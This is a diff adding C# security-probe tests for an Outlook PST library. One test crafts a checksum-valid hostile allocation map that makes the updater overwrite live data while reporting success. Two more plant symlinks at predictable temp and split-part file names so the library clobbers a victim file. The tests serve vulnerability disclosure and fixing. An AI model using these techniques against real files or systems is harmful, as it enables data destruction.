@@ -1,0 +1,161 @@
+using System.Buffers.Binary;
+using OutlookPst;
+using OutlookPst.Foundation;
+using OutlookPst.Ndb;
+using OutlookPst.Messaging;
+using OutlookPst.Tests.Support;
+
+namespace OutlookPst.Tests;
+
+// Attacker's-eye security probes for the in-place updater and the file-system surface.
+// These confirm NEW holes in the current (fixed) tree; nothing here is a fix.
+public sealed class SecProbeWriter : IDisposable
+{
+    private readonly TempDirectory _dir = new();
+    public void Dispose() => _dir.Dispose();
+
+    private string Many(int n)
+    {
+        var path = _dir.File($"many-{n}.pst");
+        Pst.Write(path, top =>
+        {
+            var bulk = top.AddFolder("Bulk");
+            for (int i = 0; i < n; i++) bulk.AddMessage(StoreWriterTests.Mail($"Message {i:D4}", read: i % 3 == 0));
+            top.AddFolder("Archive");
+        });
+        return path;
+    }
+
+    private static void FixHeaderChecksums(byte[] file)
+    {
+        BinaryPrimitives.WriteUInt32LittleEndian(file.AsSpan(4), Crc.Compute(file.AsSpan(8, 471)));
+        BinaryPrimitives.WriteUInt32LittleEndian(file.AsSpan(524), Crc.Compute(file.AsSpan(8, 516)));
+    }
+
+    // ---------------------------------------------------------------------------------------------
+    // FINDING 1: a hostile but internally-valid AMap (fAMapValid=2) that marks live space as free
+    // makes the in-place updater allocate new blocks ON TOP of live blocks. Commit reports success;
+    // the file is corrupted. The promise "nothing the file uses is written over" is broken.
+    [Fact]
+    public void Hostile_AMap_marking_live_space_free_overwrites_live_data_and_Complete_reports_success()
+    {
+        var path = Many(600);
+        var work = _dir.File("amap-attack.pst");
+        File.Copy(path, work, overwrite: true);
+
+        using (var pst = PstFile.Open(work))
+        {
+            Assert.Equal(0x02, pst.Header.AMapValid);
+            Assert.Empty(NdbConsistency.Problems(pst)); // sound before the attack
+        }
+        byte[] original = File.ReadAllBytes(work);
+
+        // Zero the data bytes of region 0's AMap so every unit in it reads as free, then repair the
+        // page's own CRC so the reader accepts it. fAMapValid stays 2 — the maps are "trusted".
+        var bytes = File.ReadAllBytes(work);
+        int amap = (int)PstConstants.FirstAMapOffset;        // 0x4400
+        int t = NdbFormat.PageTrailerOffset;                 // 496
+        bytes.AsSpan(amap, t).Clear();                       // all units free
+        BinaryPrimitives.WriteUInt32LittleEndian(bytes.AsSpan(amap + t + 4), Crc.Compute(bytes.AsSpan(amap, t)));
+        FixHeaderChecksums(bytes);
+        File.WriteAllBytes(work, bytes);
+
+        // A completely ordinary change: add one message. The updater allocates its block from the
+        // "free" space at victimOffset and writes straight over the live block there.
+        PstExportResult result;
+        using (var session = PstExportSession.Update(work))
+        {
+            session.AddMessage("Archive", StoreWriterTests.Mail("attacker", read: true));
+            result = session.Complete();
+        }
+
+        // The call reports full success.
+        Assert.Empty(result.Failures);
+        Console.WriteLine($"[F1] Complete() reported success, Failures={result.Failures.Count}");
+
+        // Prove live bytes were written over: the committed file differs from the original in the
+        // region that was "free" according to the hostile map, and the file no longer opens / checks.
+        byte[] now = File.ReadAllBytes(work);
+        int firstDiff = -1;
+        for (int i = (int)PstConstants.FirstAMapOffset; i < Math.Min(original.Length, now.Length); i++)
+            if (original[i] != now[i]) { firstDiff = i; break; }
+        Console.WriteLine($"[F1] first changed byte of pre-existing data at 0x{firstDiff:X}");
+
+        bool damaged;
+        try
+        {
+            using var pst = PstFile.Open(work);
+            var problems = NdbConsistency.Problems(pst).ToList();
+            var overlaps = problems.Where(p => p.Contains("overlaps")).ToList();
+            damaged = problems.Count > 0;
+            Console.WriteLine($"[F1] reopened; ndb-problems={problems.Count} overlaps={overlaps.Count}");
+            foreach (var p in overlaps.Take(3)) Console.WriteLine($"[F1]   {p}");
+        }
+        catch (Exception ex)
+        {
+            damaged = true;
+            Console.WriteLine($"[F1] reopen threw {ex.GetType().Name}: {ex.Message}");
+        }
+
+        Assert.True(damaged, "The file was not damaged by the update.");
+    }
+
+    // ---------------------------------------------------------------------------------------------
+    // FINDING 2: predictable side-car file names opened with FileMode.Create (not CreateNew) follow a
+    // pre-planted symlink, so an attacker who can write into the (possibly shared) output directory
+    // makes the library truncate/overwrite an arbitrary victim file. Shown on the resume manifest's
+    // temp file, which CreateResumable writes synchronously at construction.
+    [Fact]
+    public void Resumable_manifest_temp_follows_a_planted_symlink_and_clobbers_the_victim()
+    {
+        if (OperatingSystem.IsWindows()) return; // symlink creation needs privilege on Windows
+        string victim = _dir.File("victim-secret.txt");
+        File.WriteAllText(victim, "IMPORTANT PRE-EXISTING DATA THE CALLER OWNS");
+        long before = new FileInfo(victim).Length;
+
+        string outPath = _dir.File("export.pst");
+        string manifestTmp = outPath + ".resume.tmp";       // fully predictable
+        // Attacker plants the symlink before the export runs.
+        File.CreateSymbolicLink(manifestTmp, victim);
+
+        // Merely opening a resumable export writes the manifest via File.WriteAllLines (FileMode.Create).
+        using (var session = PstExportSession.CreateResumable(outPath))
+            session.Complete();
+
+        string victimNow = File.ReadAllText(victim);
+        Console.WriteLine($"[F2] victim length {before} -> {new FileInfo(victim).Length}");
+        Console.WriteLine($"[F2] victim content now: {victimNow.Replace("\n", "\\n")}");
+        Assert.DoesNotContain("IMPORTANT PRE-EXISTING DATA", victimNow);
+        Assert.Contains("OutlookPst resumable export", victimNow); // the manifest was written through the link
+    }
+
+    // Same class of bug, shown on the numbered part file of a split export: the caller only named
+    // export.pst, yet export-002.pst is opened with FileMode.Create and follows a planted symlink.
+    [Fact]
+    public void Split_part_file_follows_a_planted_symlink_and_clobbers_the_victim()
+    {
+        if (OperatingSystem.IsWindows()) return;
+        string victim = _dir.File("victim2.bin");
+        File.WriteAllBytes(victim, Enumerable.Repeat((byte)0xAB, 4096).ToArray());
+
+        string outPath = _dir.File("split.pst");
+        string part2 = _dir.File("split-002.pst");
+        File.CreateSymbolicLink(part2, victim);
+
+        // Small region limit so part 1 fills quickly and the export rolls to part 2 (the test seam
+        // CreateWithAutoRoll keeps the data small; the file path logic is identical to CreateSplit).
+        using (var session = PstExportSession.CreateWithAutoRoll(outPath, autoRollBytes: 0, regionLimit: 1))
+        {
+            for (int i = 0; i < 4000; i++)
+                session.AddMessage("Bulk", StoreWriterTests.Mail($"m{i:D4}", read: true));
+            session.Complete();
+        }
+
+        byte[] after = File.ReadAllBytes(victim);
+        bool clobbered = after.Length < 4096 || after[0] == 0x21 /* '!' of !BDN */ || !after.Take(16).All(b => b == 0xAB);
+        Console.WriteLine($"[F2b] part2 is symlink: {new FileInfo(part2).Attributes}");
+        Console.WriteLine($"[F2b] victim first bytes: {BitConverter.ToString(after.Take(8).ToArray())} len={after.Length}");
+        Console.WriteLine($"[F2b] victim clobbered through the symlink: {clobbered}");
+        Assert.True(clobbered, "part 2 did not write through the planted symlink");
+    }
+}
